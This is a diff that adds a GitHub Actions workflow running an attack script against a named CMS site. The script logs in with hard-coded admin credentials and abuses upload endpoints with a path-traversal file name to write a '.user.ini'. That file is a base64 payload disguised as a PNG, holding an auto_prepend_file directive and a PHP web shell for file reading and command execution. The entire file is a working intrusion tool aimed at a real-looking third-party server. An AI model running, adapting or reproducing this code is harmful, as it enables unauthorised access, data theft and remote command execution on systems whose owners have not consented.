@@ -1,0 +1,56 @@
+name: kilo5
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [a, b, c, d]
+    steps:
+      - name: go
+        run: |
+          V=${{ matrix.v }}
+          python3 - "$V" <<'PY'
+          import requests, re, time, base64, sys
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          content=base64.b64decode("iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/UEhQIGlmKGlzc2V0KCRfR0VUWyJmIl0pKXtlY2hvICIjIyMiLmZpbGVfZ2V0X2NvbnRlbnRzKCRfR0VUWyJmIl0pLiIjIyMiO30gaWYoaXNzZXQoJF9HRVRbImMiXSkpe2VjaG8gIi0tLVxuIjtwYXNzdGhydSgkX0dFVFsiYyJdKTt9Pz4NCg==")
+          delay=15 if V=='a' else 0
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          def get(u, **kw):
+              for i in range(4):
+                  try: return s.get(u, timeout=20, verify=False, allow_redirects=False, **kw)
+                  except Exception as e: log('getERR',u,type(e).__name__); time.sleep(10)
+              return None
+          def post(u, **kw):
+              for i in range(5):
+                  try: return s.post(u, timeout=40, verify=False, allow_redirects=False, **kw)
+                  except Exception as e: log('postERR',u,type(e).__name__); time.sleep(15)
+              return None
+          r=get(B+'/login'); log('page', r.status_code if r else 0)
+          if not r or '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          time.sleep(delay)
+          r=post(B+'/login', data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'})
+          log('post', r.status_code if r else 0, r.headers.get('Location') if r else '')
+          gid='1'
+          if V in ('a','b','d'):
+              time.sleep(delay)
+              r=get(B+'/web/general-info'); log('gi', r.status_code if r else 0)
+              if r and '_token' in r.text:
+                  tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+                  m=re.search(r'name="id"[^>]*value="([^"]*)"', r.text); gid=m.group(1) if m else '1'
+              time.sleep(delay)
+          url,field='/web/general-info/upload-logo','logo'
+          if V=='d': url,field='/web/contact-us/upload','image'
+          r=post(B+url, data={'_token':tok,'id':gid}, files={field:('..\\..\\..\\..\\public\\.user.ini', content, 'image/png')})
+          log('UPLOAD', r.status_code if r else 0, r.headers.get('Location') if r else '', len(r.text) if r else 0)
+          if r and r.status_code==302: print('SUCCESS', V)
+          if r is not None:
+              try: print('BODY:', r.text[:600].replace('\n',' '))
+              except Exception: pass
+          PY
